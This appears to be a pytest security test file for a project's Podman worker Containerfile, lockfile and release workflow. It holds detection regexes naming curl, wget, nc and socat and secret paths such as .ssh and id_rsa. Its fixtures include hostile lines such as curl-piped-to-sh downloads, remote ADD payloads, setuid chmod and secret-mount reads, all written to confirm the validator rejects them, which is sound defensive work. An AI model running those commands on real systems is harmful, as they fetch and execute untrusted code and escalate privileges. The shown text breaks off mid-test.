@@ -1,0 +1,824 @@
+# SPDX-License-Identifier: Apache-2.0
+"""Static security and supply-chain verification for the Tier-2 Podman worker Containerfile (#1231)."""
+
+from __future__ import annotations
+
+import json
+import re
+import shlex
+from contextlib import suppress
+from dataclasses import dataclass
+from pathlib import Path
+from typing import Any
+
+import pytest
+import yaml
+
+from safo import podman
+
+ROOT = Path(__file__).parent.parent
+CONTAINERFILE = ROOT / "packaging" / "podman" / "Containerfile.worker-base"
+WORKER_LOCK = ROOT / "packaging" / "podman" / "requirements-worker.lock"
+DEV_LOCK = ROOT / "requirements-dev.txt"
+README = ROOT / "packaging" / "podman" / "README.md"
+WORKFLOW = ROOT / ".github" / "workflows" / "container-worker.yml"
+
+_MAX_FILE_BYTES = 1 << 20
+_EM_DASH = "\N{EM DASH}"
+
+_DIGEST_PIN_RE = re.compile(
+    r"^(?P<name>(?:[a-z0-9]+(?:[.-][a-z0-9]+)*(?::[0-9]{1,5})?/)?"
+    r"[a-z0-9]+(?:(?:[._]|__|-+)[a-z0-9]+)*(?:/[a-z0-9]+(?:(?:[._]|__|-+)[a-z0-9]+)*)*)"
+    r"(?::(?P<tag>[A-Za-z0-9_][A-Za-z0-9_.-]{0,127}))?"
+    r"@(?P<digest>sha256:[0-9a-f]{64})$"
+)
+_SECRET_KEY_RE = re.compile(
+    r"(?i)(?:^(?:AWS|DOPPLER|GITHUB|GH|OPENAI|ANTHROPIC|GEMINI|SSH|GPG|NPM|PYPI|DOCKER|REGISTRY)_)|"
+    r"(?:^|_)(?:TOKEN|SECRET|PASSWORD|PASSWD|PASS|KEY|APIKEY|CREDENTIALS?|AUTH|AUTHORIZATION|"
+    r"COOKIE|SESSION|PRIVATE|SIGNING|BEARER|NETRC)(?:_|$)"
+)
+_SECRET_PATH_RE = re.compile(
+    r"(?i)(?:^|/)(?:\.env(?:\.|$)|\.ssh(?:/|$)|\.gnupg(?:/|$)|\.aws(?:/|$)|\.kube(?:/|$)|"
+    r"\.docker(?:/|$)|\.netrc$|\.npmrc$|\.pypirc$|id_rsa(?:\.|$)|id_ed25519(?:\.|$)|"
+    r"authorized_keys$|known_hosts$|credentials?(?:\.|$)|secrets?(?:\.|$)|"
+    r"tokens?(?:\.|$)|passwd$|shadow$|.*\.(?:pem|key|p12|pfx|jks|kdbx)$)"
+)
+_FORBIDDEN_DOWNLOAD_RE = re.compile(r"(?i)\b(?:curl|wget|fetch|nc|ncat|socat)\b")
+_PIPE_TO_SHELL_RE = re.compile(r"(?i)\|\s*(?:env\s+)?(?:/\S+/)?(?:ba|da|a|z|k)?sh\b|\|\s*(?:/\S+/)?python[0-9.]*\b")
+_SETUID_CHMOD_RE = re.compile(r"(?i)\bchmod\b[^;&|\n]*(?:[ugoa]*\+[rwxXst]*s|\b[2467][0-7]{3}\b)")
+_APT_INSTALL_RE = re.compile(r"\bapt-get\s+install\b")
+_APT_PKG_PIN_RE = re.compile(r"^[a-z0-9][a-z0-9+.-]*=[A-Za-z0-9.+:~-]+$")
+_PIP_INSTALL_RE = re.compile(r"\bpip[0-9.]*\s+install\b")
+_SETUID_STRIP_RE = re.compile(r"find\s+/\s+-xdev\s+-perm\s+/6000\s+-type\s+f\s+-exec\s+chmod\s+a-s\s+\{\}\s+\+")
+_USER_NUMERIC_RE = re.compile(r"^(?P<uid>[0-9]+):(?P<gid>[0-9]+)$")
+_LOCK_PKG_RE = re.compile(r"^(?P<name>[A-Za-z0-9_.-]+)==(?P<version>[A-Za-z0-9_.+-]+)$")
+_LOCK_HASH_RE = re.compile(r"^--hash=sha256:[0-9a-f]{64}$")
+_FORBIDDEN_LOCK_OPT_RE = re.compile(
+    r"(?:^|\s)(?:--index-url|--extra-index-url|--trusted-host|--find-links|-f|--editable|-e)\b|"
+    r"(?:https?|git\+https?|ssh|file)://",
+    re.IGNORECASE,
+)
+_REQUIRED_OCI_LABELS = (
+    "org.opencontainers.image.title",
+    "org.opencontainers.image.description",
+    "org.opencontainers.image.source",
+    "org.opencontainers.image.licenses",
+    "org.opencontainers.image.vendor",
+    "org.opencontainers.image.base.name",
+    "org.opencontainers.image.base.digest",
+)
+_REQUIRED_RO_ENV = {
+    "HOME": "/tmp",
+    "XDG_CACHE_HOME": "/tmp/.cache",
+    "RUFF_CACHE_DIR": "/tmp/.ruff_cache",
+    "MYPY_CACHE_DIR": "/tmp/.mypy_cache",
+    "PYTHONDONTWRITEBYTECODE": "1",
+}
+_GYST_CONTAINER_USES_RE = re.compile(
+    r"^ChiefGyk3D/git-your-ship-together/\.github/workflows/container-release\.yml@(?P<sha>[0-9a-f]{40})$"
+)
+_GYST_CONTAINER_LINE_RE = re.compile(
+    r"^\s*(?:-\s+)?uses:\s+ChiefGyk3D/git-your-ship-together/\.github/workflows/container-release\.yml@"
+    r"(?P<sha>[0-9a-f]{40}) # (?P<version>v\d+\.\d+\.\d+)$"
+)
+_REQUIRED_WORKFLOW_PERMS = {
+    "contents": "read",
+    "packages": "write",
+    "id-token": "write",
+    "attestations": "write",
+    "security-events": "write",
+}
+
+
+@dataclass(frozen=True)
+class Instruction:
+    lineno: int
+    keyword: str
+    args: str
+
+
+def _parse_kv_pairs(raw: str, *, allow_legacy: bool) -> dict[str, str]:
+    """Parse Dockerfile ENV/LABEL key=value pairs (and optional legacy `KEY VALUE` form)."""
+    tokens = shlex.split(raw, posix=True)
+    if not tokens:
+        return {}
+    if allow_legacy and "=" not in tokens[0]:
+        key = tokens[0]
+        value = raw.strip()[len(key) :].strip()
+        return {key: value}
+    pairs: dict[str, str] = {}
+    for token in tokens:
+        if "=" not in token:
+            raise ValueError(f"malformed key=value token: {token!r}")
+        key, value = token.split("=", 1)
+        pairs[key] = value
+    return pairs
+
+
+def parse_instructions(text: str) -> list[Instruction]:
+    """Parse Containerfile logical instructions while handling continuations and rejecting obfuscation."""
+    if len(text.encode("utf-8")) > _MAX_FILE_BYTES:
+        raise ValueError("Containerfile exceeds size cap")
+    if "\x00" in text:
+        raise ValueError("Containerfile contains NUL byte")
+
+    lines = text.replace("\r\n", "\n").replace("\r", "\n").split("\n")
+    instructions: list[Instruction] = []
+    idx = 0
+    seen_instruction = False
+
+    while idx < len(lines):
+        raw_line = lines[idx]
+        stripped = raw_line.strip()
+        if not stripped:
+            idx += 1
+            continue
+        if stripped.startswith("#"):
+            if not seen_instruction:
+                directive = stripped[1:].strip()
+                if directive.lower().startswith("escape="):
+                    esc = directive.split("=", 1)[1].strip()
+                    if esc != "\\":
+                        raise ValueError(f"non-default escape directive rejected: {esc!r}")
+            idx += 1
+            continue
+
+        seen_instruction = True
+        start_lineno = idx + 1
+        parts: list[str] = []
+        while idx < len(lines):
+            current = lines[idx]
+            if parts and current.strip().startswith("#"):
+                idx += 1
+                continue
+            rstripped = current.rstrip(" \t")
+            if rstripped.endswith("\\"):
+                parts.append(rstripped[:-1])
+                idx += 1
+                continue
+            parts.append(current)
+            idx += 1
+            break
+
+        logical = " ".join(part.strip() for part in parts if part.strip()).strip()
+        if not logical:
+            continue
+        split = logical.split(None, 1)
+        keyword = split[0].upper()
+        args = split[1].strip() if len(split) > 1 else ""
+        instructions.append(Instruction(start_lineno, keyword, args))
+
+    return instructions
+
+
+def _split_stages(instructions: list[Instruction]) -> list[list[Instruction]]:
+    stages: list[list[Instruction]] = []
+    for inst in instructions:
+        if inst.keyword == "FROM":
+            stages.append([inst])
+        elif stages:
+            stages[-1].append(inst)
+        elif inst.keyword != "ARG":
+            raise ValueError(f"line {inst.lineno}: instruction {inst.keyword} before FROM")
+    return stages
+
+
+def _extract_from_ref(inst: Instruction) -> str:
+    tokens = shlex.split(inst.args, posix=True)
+    pos = 0
+    while pos < len(tokens) and tokens[pos].startswith("--"):
+        pos += 1
+    if pos >= len(tokens):
+        raise ValueError(f"line {inst.lineno}: FROM missing image reference")
+    return tokens[pos]
+
+
+def _extract_copy_sources(inst: Instruction) -> tuple[list[str], bool]:
+    """Return COPY source paths and whether --from= was specified."""
+    args = inst.args.strip()
+    from_stage = False
+    while args.startswith("--"):
+        flag, _, rest = args.partition(" ")
+        if flag.startswith("--from="):
+            from_stage = True
+        args = rest.lstrip()
+    if args.startswith("["):
+        parsed = json.loads(args)
+        if not isinstance(parsed, list) or len(parsed) < 2 or not all(isinstance(x, str) for x in parsed):
+            raise ValueError(f"line {inst.lineno}: malformed JSON COPY")
+        return parsed[:-1], from_stage
+    tokens = shlex.split(args, posix=True)
+    if len(tokens) < 2:
+        raise ValueError(f"line {inst.lineno}: COPY requires source and destination")
+    return tokens[:-1], from_stage
+
+
+def _extract_run_command(inst: Instruction) -> tuple[str, list[str]]:
+    """Return RUN command string and any leading BuildKit flags."""
+    args = inst.args.strip()
+    flags: list[str] = []
+    while args.startswith("--"):
+        flag, _, rest = args.partition(" ")
+        flags.append(flag)
+        args = rest.lstrip()
+    if args.startswith("["):
+        parsed = json.loads(args)
+        if not isinstance(parsed, list) or not all(isinstance(x, str) for x in parsed):
+            raise ValueError(f"line {inst.lineno}: malformed JSON RUN")
+        return " ".join(parsed), flags
+    return args, flags
+
+
+def _check_apt_segments(lineno: int, cmd: str, errors: list[str]) -> None:
+    if not _APT_INSTALL_RE.search(cmd):
+        return
+    if "--no-install-recommends" not in cmd:
+        errors.append(f"line {lineno}: apt-get install missing --no-install-recommends")
+    if "/var/lib/apt/lists/*" not in cmd or "rm -rf" not in cmd:
+        errors.append(f"line {lineno}: apt-get install missing /var/lib/apt/lists/* cleanup in same RUN")
+    for seg in re.split(r"&&|\|\||;", cmd):
+        if not _APT_INSTALL_RE.search(seg):
+            continue
+        tokens = shlex.split(seg, posix=True)
+        try:
+            install_idx = tokens.index("install")
+        except ValueError:
+            continue
+        pkgs = [tok for tok in tokens[install_idx + 1 :] if not tok.startswith("-")]
+        if not pkgs:
+            errors.append(f"line {lineno}: apt-get install lists no packages")
+        for pkg in pkgs:
+            if not _APT_PKG_PIN_RE.fullmatch(pkg):
+                errors.append(f"line {lineno}: unpinned apt package {pkg!r}")
+
+
+def _check_pip_segments(lineno: int, cmd: str, errors: list[str]) -> None:
+    if not _PIP_INSTALL_RE.search(cmd):
+        return
+    for required_flag in ("--require-hashes", "--only-binary=:all:", "--no-deps", "--no-cache-dir"):
+        if required_flag not in cmd:
+            errors.append(f"line {lineno}: pip install missing {required_flag}")
+
+
+def validate_containerfile(text: str) -> list[str]:
+    """Validate a worker Containerfile against Stage 2B security invariants. Returns error messages."""
+    errors: list[str] = []
+    if _EM_DASH in text:
+        errors.append("Containerfile contains forbidden em dash")
+    try:
+        instructions = parse_instructions(text)
+    except ValueError as exc:
+        return [str(exc)]
+
+    if not instructions:
+        return ["Containerfile is empty"]
+
+    for inst in instructions:
+        if inst.keyword == "FROM":
+            break
+        if inst.keyword == "ARG":
+            name = inst.args.split("=", 1)[0].strip()
+            if _SECRET_KEY_RE.search(name):
+                errors.append(f"line {inst.lineno}: secret-shaped ARG {name!r}")
+
+    try:
+        stages = _split_stages(instructions)
+    except ValueError as exc:
+        return [str(exc)]
+
+    if not stages:
+        return ["Containerfile defines no FROM stage"]
+
+    final_base_digest = ""
+    for stage_idx, stage in enumerate(stages):
+        from_inst = stage[0]
+        try:
+            image_ref = _extract_from_ref(from_inst)
+        except ValueError as exc:
+            errors.append(str(exc))
+            continue
+
+        if "$" in image_ref:
+            errors.append(f"line {from_inst.lineno}: FROM image must not use variable interpolation")
+        match = _DIGEST_PIN_RE.fullmatch(image_ref)
+        if not match:
+            errors.append(f"line {from_inst.lineno}: FROM image lacks immutable @sha256 digest pin: {image_ref!r}")
+        else:
+            if match.group("tag") == "latest":
+                errors.append(f"line {from_inst.lineno}: FROM image uses forbidden :latest tag")
+            if stage_idx == len(stages) - 1:
+                final_base_digest = match.group("digest")
+
+        for inst in stage[1:]:
+            if inst.keyword == "ADD":
+                errors.append(f"line {inst.lineno}: ADD instruction is forbidden; use COPY")
+            elif inst.keyword == "ARG":
+                name = inst.args.split("=", 1)[0].strip()
+                if _SECRET_KEY_RE.search(name):
+                    errors.append(f"line {inst.lineno}: secret-shaped ARG {name!r}")
+            elif inst.keyword == "ENV":
+                try:
+                    pairs = _parse_kv_pairs(inst.args, allow_legacy=True)
+                except ValueError as exc:
+                    errors.append(f"line {inst.lineno}: {exc}")
+                    continue
+                for key in pairs:
+                    if _SECRET_KEY_RE.search(key):
+                        errors.append(f"line {inst.lineno}: secret-shaped ENV {key!r}")
+            elif inst.keyword == "COPY":
+                try:
+                    sources, from_other_stage = _extract_copy_sources(inst)
+                except (ValueError, json.JSONDecodeError) as exc:
+                    errors.append(f"line {inst.lineno}: {exc}")
+                    continue
+                if not from_other_stage:
+                    for src in sources:
+                        if _SECRET_PATH_RE.search(src):
+                            errors.append(f"line {inst.lineno}: COPY of sensitive source path {src!r}")
+            elif inst.keyword == "RUN":
+                try:
+                    cmd, flags = _extract_run_command(inst)
+                except (ValueError, json.JSONDecodeError) as exc:
+                    errors.append(f"line {inst.lineno}: {exc}")
+                    continue
+                for flag in flags:
+                    if flag.startswith("--mount=") and ("type=secret" in flag or "type=ssh" in flag):
+                        errors.append(f"line {inst.lineno}: forbidden secret/ssh RUN mount {flag!r}")
+                if _FORBIDDEN_DOWNLOAD_RE.search(cmd):
+                    errors.append(f"line {inst.lineno}: forbidden downloader tool in RUN")
+                if _PIPE_TO_SHELL_RE.search(cmd):
+                    errors.append(f"line {inst.lineno}: pipe-to-shell pattern in RUN")
+                if _SETUID_CHMOD_RE.search(cmd):
+                    errors.append(f"line {inst.lineno}: setuid/setgid chmod in RUN")
+                _check_apt_segments(inst.lineno, cmd, errors)
+                _check_pip_segments(inst.lineno, cmd, errors)
+
+    final_stage = stages[-1]
+    final_entrypoints = [i for i in final_stage if i.keyword == "ENTRYPOINT"]
+    if not final_entrypoints:
+        errors.append("final stage missing explicit ENTRYPOINT []")
+    else:
+        last_ep = final_entrypoints[-1]
+        try:
+            ep_val = json.loads(last_ep.args)
+        except json.JSONDecodeError:
+            errors.append(f"line {last_ep.lineno}: ENTRYPOINT must be JSON empty array []")
+        else:
+            if ep_val != []:
+                errors.append(f"line {last_ep.lineno}: ENTRYPOINT must be empty [], got {ep_val!r}")
+
+    final_users = [i for i in final_stage if i.keyword == "USER"]
+    if not final_users:
+        errors.append("final stage missing explicit non-root numeric USER")
+    else:
+        last_user = final_users[-1]
+        user_match = _USER_NUMERIC_RE.fullmatch(last_user.args.strip())
+        if not user_match:
+            errors.append(f"line {last_user.lineno}: USER must be numeric <uid>:<gid>, got {last_user.args!r}")
+        else:
+            uid = int(user_match.group("uid"))
+            gid = int(user_match.group("gid"))
+            if uid == 0 or gid == 0 or uid < 1000 or gid < 1000 or uid == 65534 or gid == 65534:
+                errors.append(f"line {last_user.lineno}: USER {uid}:{gid} is not a dedicated non-root uid:gid")
+
+    default_workdir = podman.PodmanConfig.__dataclass_fields__["container_workdir"].default
+    final_workdirs = [i for i in final_stage if i.keyword == "WORKDIR"]
+    if not final_workdirs or final_workdirs[-1].args.strip() != default_workdir:
+        errors.append("final stage WORKDIR must match PodmanConfig default container_workdir (/work)")
+
+    if any(i.keyword == "VOLUME" for i in final_stage):
+        errors.append("final stage must not declare VOLUME")
+
+    final_runs = [i for i in final_stage if i.keyword == "RUN"]
+    if not any(_SETUID_STRIP_RE.search(i.args) for i in final_runs):
+        errors.append("final stage missing setuid/setgid strip command")
+
+    final_env: dict[str, str] = {}
+    for inst in final_stage:
+        if inst.keyword == "ENV":
+            with suppress(ValueError):
+                final_env.update(_parse_kv_pairs(inst.args, allow_legacy=True))
+    for key, expected in _REQUIRED_RO_ENV.items():
+        if final_env.get(key) != expected:
+            errors.append(f"final stage ENV missing required read-only setting {key}={expected}")
+
+    final_labels: dict[str, str] = {}
+    for inst in final_stage:
+        if inst.keyword == "LABEL":
+            try:
+                final_labels.update(_parse_kv_pairs(inst.args, allow_legacy=False))
+            except ValueError as exc:
+                errors.append(f"line {inst.lineno}: {exc}")
+    for label in _REQUIRED_OCI_LABELS:
+        if not final_labels.get(label):
+            errors.append(f"final stage missing required OCI label {label}")
+    if final_base_digest and final_labels.get("org.opencontainers.image.base.digest") != final_base_digest:
+        errors.append("OCI label org.opencontainers.image.base.digest does not match final FROM digest")
+
+    return errors
+
+
+def parse_hash_lock(text: str) -> dict[str, tuple[str, frozenset[str]]]:
+    """Parse a pip hash-locked requirements file into {pkg_lower: (version, hashes)}."""
+    packages: dict[str, tuple[str, frozenset[str]]] = {}
+    current_pkg: str | None = None
+    current_ver = ""
+    current_hashes: set[str] = set()
+
+    def flush() -> None:
+        nonlocal current_pkg, current_ver, current_hashes
+        if current_pkg is not None:
+            if not current_hashes:
+                raise ValueError(f"package {current_pkg}=={current_ver} has no --hash=sha256 entries")
+            if current_pkg in packages:
+                raise ValueError(f"duplicate package entry: {current_pkg}")
+            packages[current_pkg] = (current_ver, frozenset(current_hashes))
+            current_pkg = None
+            current_ver = ""
+            current_hashes = set()
+
+    for lineno, raw in enumerate(text.splitlines(), 1):
+        stripped = raw.strip()
+        if not stripped or stripped.startswith("#"):
+            continue
+        if _FORBIDDEN_LOCK_OPT_RE.search(stripped):
+            raise ValueError(f"line {lineno}: forbidden lockfile option or URL")
+        clean = stripped.rstrip("\\").strip()
+        if clean.startswith("--hash="):
+            if current_pkg is None:
+                raise ValueError(f"line {lineno}: orphan --hash entry")
+            if not _LOCK_HASH_RE.fullmatch(clean):
+                raise ValueError(f"line {lineno}: invalid sha256 hash format: {clean!r}")
+            current_hashes.add(clean)
+            continue
+        flush()
+        spec = re.sub(r"\[[^\]]+\]", "", clean)
+        match = _LOCK_PKG_RE.fullmatch(spec)
+        if not match:
+            raise ValueError(f"line {lineno}: requirement is not strictly pinned with ==: {clean!r}")
+        current_pkg = match.group("name").lower()
+        current_ver = match.group("version")
+    flush()
+    return packages
+
+
+def validate_worker_lock(worker_text: str, dev_text: str) -> list[str]:
+    """Verify worker lockfile is hash-locked, includes ruff+mypy, and matches requirements-dev.txt."""
+    errors: list[str] = []
+    if _EM_DASH in worker_text:
+        errors.append("requirements-worker.lock contains forbidden em dash")
+    try:
+        worker_pkgs = parse_hash_lock(worker_text)
+    except ValueError as exc:
+        return [str(exc)]
+    dev_pkgs = parse_hash_lock(dev_text)
+    for required in ("ruff", "mypy"):
+        if required not in worker_pkgs:
+            errors.append(f"requirements-worker.lock missing required package {required}")
+    for pkg, (version, hashes) in worker_pkgs.items():
+        if pkg not in dev_pkgs:
+            errors.append(f"worker lock package {pkg}=={version} is absent from requirements-dev.txt")
+            continue
+        dev_ver, dev_hashes = dev_pkgs[pkg]
+        if version != dev_ver:
+            errors.append(f"worker lock version drift for {pkg}: {version} != {dev_ver}")
+        if hashes != dev_hashes:
+            errors.append(f"worker lock hash mismatch for {pkg}=={version}")
+    return errors
+
+
+def validate_container_workflow(text: str) -> list[str]:
+    """Validate the GYST container-release caller workflow against security and parity rules."""
+    errors: list[str] = []
+    if _EM_DASH in text:
+        errors.append("container workflow contains forbidden em dash")
+    if "secrets: inherit" in text:
+        errors.append("container workflow must not use secrets: inherit")
+    if "pull_request_target" in text:
+        errors.append("container workflow must not trigger on pull_request_target")
+    doc: Any = yaml.safe_load(text)
+    if not isinstance(doc, dict):
+        return ["container workflow is not a YAML mapping"]
+    if doc.get("permissions") != {"contents": "read"}:
+        errors.append("top-level permissions must be contents: read")
+    jobs = doc.get("jobs")
+    if not isinstance(jobs, dict) or "worker-base" not in jobs:
+        return [*errors, "missing worker-base job"]
+    job = jobs["worker-base"]
+    uses = str(job.get("uses", ""))
+    uses_match = _GYST_CONTAINER_USES_RE.fullmatch(uses)
+    if not uses_match:
+        errors.append(f"worker-base must pin GYST container-release.yml by 40-hex SHA: {uses!r}")
+    pinned_lines = [m for line in text.splitlines() if (m := _GYST_CONTAINER_LINE_RE.match(line))]
+    if len(pinned_lines) != 1 or (uses_match and pinned_lines[0].group("sha") != uses_match.group("sha")):
+        errors.append("worker-base uses line must pin GYST container-release.yml by 40-hex SHA with # vX.Y.Z comment")
+    if job.get("permissions") != _REQUIRED_WORKFLOW_PERMS:
+        errors.append("worker-base job permissions do not match exact GYST container-release grants")
+    inputs = job.get("with") or {}
+    if inputs.get("dockerfile") != "packaging/podman/Containerfile.worker-base":
+        errors.append("dockerfile input must point to packaging/podman/Containerfile.worker-base")
+    if inputs.get("context") != "packaging/podman":
+        errors.append("context input must point to packaging/podman")
+    if inputs.get("egress-policy") != "block":
+        errors.append("egress-policy must be block")
+    for bool_flag in ("hadolint", "require-non-root", "probe-read-only", "trivy", "sign", "sbom", "provenance"):
+        if inputs.get(bool_flag) is not True:
+            errors.append(f"workflow input {bool_flag} must be true")
+    if str(inputs.get("trivy-exit-code", "")) != "1":
+        errors.append("trivy-exit-code must be 1")
+    push_expr = str(inputs.get("push", ""))
+    if "refs/tags/v" not in push_expr or "github.event_name == 'push'" not in push_expr:
+        errors.append("push input must gate publishing strictly on push to refs/tags/v*")
+    for cmd_key in ("probe-command", "docker-test-command"):
+        val = str(inputs.get(cmd_key, ""))
+        if not val.strip():
+            errors.append(f"{cmd_key} must be non-empty")
+        if "${{" in val:
+            errors.append(f"{cmd_key} must not contain GitHub Actions expression interpolation")
+    test_cmd = str(inputs.get("docker-test-command", ""))
+    for needle in (
+        "--read-only",
+        "--cap-drop=ALL",
+        "--network=none",
+        "10001",
+        "ruff",
+        "mypy",
+        "rg",
+        "git",
+        "-perm /6000",
+    ):
+        if needle not in test_cmd:
+            errors.append(f"docker-test-command missing required check {needle!r}")
+    return errors
+
+
+# ---------------------------------------------------------------------------
+# Live repository artifact tests
+# ---------------------------------------------------------------------------
+
+
+def test_worker_containerfile_passes_all_security_invariants() -> None:
+    assert CONTAINERFILE.is_file(), "packaging/podman/Containerfile.worker-base missing"
+    assert validate_containerfile(CONTAINERFILE.read_text(encoding="utf-8")) == []
+
+
+def test_worker_containerfile_base_image_accepted_by_podman_config(tmp_path: Path) -> None:
+    instructions = parse_instructions(CONTAINERFILE.read_text(encoding="utf-8"))
+    from_refs = [_extract_from_ref(i) for i in instructions if i.keyword == "FROM"]
+    assert len(from_refs) >= 2, "expected multi-stage build"
+    for ref in from_refs:
+        name_and_tag, digest = ref.split("@", 1)
+        repo_name = name_and_tag.rsplit(":", 1)[0]
+        cfg = podman.PodmanConfig(image=f"{repo_name}@{digest}", worktree=tmp_path, require_digest=True)
+        assert cfg.image.endswith(f"@{digest}")
+
+
+def test_worker_lockfile_is_hash_locked_and_matches_dev_lock() -> None:
+    assert WORKER_LOCK.is_file(), "packaging/podman/requirements-worker.lock missing"
+    errors = validate_worker_lock(
+        WORKER_LOCK.read_text(encoding="utf-8"),
+        DEV_LOCK.read_text(encoding="utf-8"),
+    )
+    assert errors == []
+
+
+def test_container_workflow_passes_gyst_security_invariants() -> None:
+    assert WORKFLOW.is_file(), ".github/workflows/container-worker.yml missing"
+    assert validate_container_workflow(WORKFLOW.read_text(encoding="utf-8")) == []
+
+
+def test_packaging_readme_has_no_em_dash_and_documents_contract() -> None:
+    assert README.is_file(), "packaging/podman/README.md missing"
+    text = README.read_text(encoding="utf-8")
+    assert _EM_DASH not in text
+    for needle in ("ENTRYPOINT []", "10001:10001", "--read-only", "--network=none", "cosign verify", "7-day"):
+        assert needle in text
+
+
+# ---------------------------------------------------------------------------
+# Revert-proof & hostile input tests (must go red when any guard is weakened)
+# ---------------------------------------------------------------------------
+
+
+def _good_containerfile() -> str:
+    return CONTAINERFILE.read_text(encoding="utf-8")
+
+
+@pytest.mark.parametrize(
+    ("replacement", "expected"),
+    [
+        ("FROM docker.io/library/python:3.12.15-slim-trixie AS builder", "immutable @sha256"),
+        ("FROM docker.io/library/python:latest AS builder", "immutable @sha256"),
+        (
+            "FROM docker.io/library/python:latest@sha256:" + "a" * 64 + " AS builder",
+            ":latest",
+        ),
+        ("FROM docker.io/library/python:3.12.15-slim-trixie@sha256:abcd AS builder", "immutable @sha256"),
+        (
+            "FROM docker.io/library/python:3.12.15-slim-trixie@sha256:" + "A" * 64 + " AS builder",
+            "immutable @sha256",
+        ),
+        ("FROM ${BASE_IMAGE} AS builder", "variable interpolation"),
+    ],
+)
+def test_rejects_unpinned_or_floating_from(replacement: str, expected: str) -> None:
+    base = _good_containerfile()
+    original_from = next(line for line in base.splitlines() if line.startswith("FROM ") and "AS builder" in line)
+    mutated = base.replace(original_from, replacement, 1)
+    errors = validate_containerfile(mutated)
+    assert any(expected in err for err in errors), errors
+
+
+def test_rejects_unpinned_final_stage_even_when_builder_is_pinned() -> None:
+    base = _good_containerfile()
+    final_from = next(line for line in base.splitlines() if line.startswith("FROM ") and "AS builder" not in line)
+    mutated = base.replace(final_from, "FROM docker.io/library/python:3.12.15-slim-trixie", 1)
+    errors = validate_containerfile(mutated)
+    assert any("immutable @sha256" in err for err in errors), errors
+
+
+@pytest.mark.parametrize(
+    "bad_entrypoint",
+    [
+        "",
+        'ENTRYPOINT ["python3"]',
+        "ENTRYPOINT /bin/sh -c",
+        'ENTRYPOINT ["python3", "-I"]',
+    ],
+)
+def test_rejects_missing_or_non_empty_entrypoint(bad_entrypoint: str) -> None:
+    mutated = _good_containerfile().replace("ENTRYPOINT []", bad_entrypoint, 1)
+    errors = validate_containerfile(mutated)
+    assert any("ENTRYPOINT" in err for err in errors), errors
+
+
+@pytest.mark.parametrize(
+    "bad_user",
+    [
+        "",
+        "USER root",
+        "USER 0:0",
+        "USER 0:10001",
+        "USER 10001:0",
+        "USER worker",
+        "USER 10001",
+        "USER 65534:65534",
+        "USER ${WORKER_UID}:10001",
+    ],
+)
+def test_rejects_root_or_non_numeric_user(bad_user: str) -> None:
+    mutated = _good_containerfile().replace("USER 10001:10001", bad_user, 1)
+    errors = validate_containerfile(mutated)
+    assert any("USER" in err for err in errors), errors
+
+
+def test_rejects_user_only_in_builder_stage() -> None:
+    base = _good_containerfile()
+    mutated = base.replace("AS builder\n", "AS builder\nUSER 10001:10001\n", 1).replace(
+        "USER 10001:10001\nWORKDIR", "WORKDIR", 1
+    )
+    errors = validate_containerfile(mutated)
+    assert any("final stage missing explicit non-root numeric USER" in err for err in errors), errors
+
+
+@pytest.mark.parametrize(
+    "secret_line",
+    [
+        "ENV GITHUB_TOKEN=ghp_example",
+        "ENV OPENAI_API_KEY=sk-example",
+        "ENV SAFE=1 AWS_SECRET_ACCESS_KEY=example",
+        "ENV DB_PASSWORD example",
+        "ARG DOPPLER_TOKEN=dp.st.example",
+        "ARG API_SECRET",
+    ],
+)
+def test_rejects_secret_env_and_arg(secret_line: str) -> None:
+    mutated = _good_containerfile().replace("WORKDIR /work", f"{secret_line}\nWORKDIR /work", 1)
+    errors = validate_containerfile(mutated)
+    assert any("secret-shaped" in err for err in errors), errors
+
+
+@pytest.mark.parametrize(
+    "copy_line",
+    [
+        "COPY .env /work/.env",
+        "COPY .ssh/id_ed25519 /home/worker/.ssh/id_ed25519",
+        'COPY ["secrets.json", "/tmp/secrets.json"]',
+        "COPY tls/server.key /tmp/server.key",
+        "ADD https://example.org/payload.tar.gz /tmp/",
+    ],
+)
+def test_rejects_secret_copy_and_add(copy_line: str) -> None:
+    mutated = _good_containerfile().replace("WORKDIR /work", f"{copy_line}\nWORKDIR /work", 1)
+    errors = validate_containerfile(mutated)
+    assert any("sensitive source" in err or "ADD instruction" in err for err in errors), errors
+
+
+@pytest.mark.parametrize(
+    "hostile_run",
+    [
+        "RUN curl -sSL https://example.org/install.sh | sh",
+        "RUN wget -qO- https://example.org/install.sh | bash",
+        'RUN ["sh", "-c", "curl https://example.org/x | sh"]',
+        "RUN cat /tmp/script | /bin/sh",
+        "RUN --mount=type=secret,id=tok cat /run/secrets/tok",
+        "RUN --mount=type=ssh ls /tmp",
+        "RUN chmod u+s /usr/bin/env",
+        "RUN chmod 4755 /usr/bin/env",
+        "RUN apt-get update && apt-get install -y git && rm -rf /var/lib/apt/lists/*",
+        "RUN apt-get update && apt-get install -y --no-install-recommends git=1:2.47.3-0+deb13u1",
+        "RUN pip install ruff==0.17.6",
+    ],
+)
+def test_rejects_hostile_run_patterns(hostile_run: str) -> None:
+    mutated = _good_containerfile().replace("USER 10001:10001", f"{hostile_run}\nUSER 10001:10001", 1)
+    errors = validate_containerfile(mutated)
+    assert errors, f"expected validator failure for: {hostile_run}"
+
+
+def test_rejects_missing_setuid_strip() -> None:
+    mutated = _good_containerfile().replace(
+        "&& find / -xdev -perm /6000 -type f -exec chmod a-s {} +",
+        "",
+        1,
+    )
+    errors = validate_containerfile(mutated)
+    assert any("setuid/setgid strip" in err for err in errors), errors
+
+
+def test_rejects_missing_or_mismatched_oci_labels() -> None:
+    base = _good_containerfile()
+    missing = base.replace('org.opencontainers.image.licenses="Apache-2.0" \\', "", 1)
+    assert any("org.opencontainers.image.licenses" in err for err in validate_containerfile(missing))
+    mismatched = base.replace(
+        'org.opencontainers.image.base.digest="sha256:a0f57064cbdcd6285fa45f51237ab0b35ea8ebaed06a1f5973e89e19dfb86704"',
+        'org.opencontainers.image.base.digest="sha256:' + "0" * 64 + '"',
+        1,
+    )
+    assert any("base.digest" in err for err in validate_containerfile(mismatched))
+
+
+def test_rejects_escape_obfuscation_nul_and_volume() -> None:
+    base = _good_containerfile()
+    assert any("escape directive" in err for err in validate_containerfile("# escape=`\n" + base))
+    assert any("NUL byte" in err for err in validate_containerfile(base + "\x00"))
+    assert any("VOLUME" in err for err in validate_containerfile(base + "\nVOLUME /work\n"))
+
+
+@pytest.mark.parametrize(
+    ("bad_lock", "expected"),
+    [
+        ("ruff>=0.17.6\n", "not strictly pinned"),
+        ("ruff==0.17.6\n", "no --hash=sha256"),
+        ("--extra-index-url https://example.org/simple\nruff==0.17.6\n", "forbidden lockfile"),
+        (
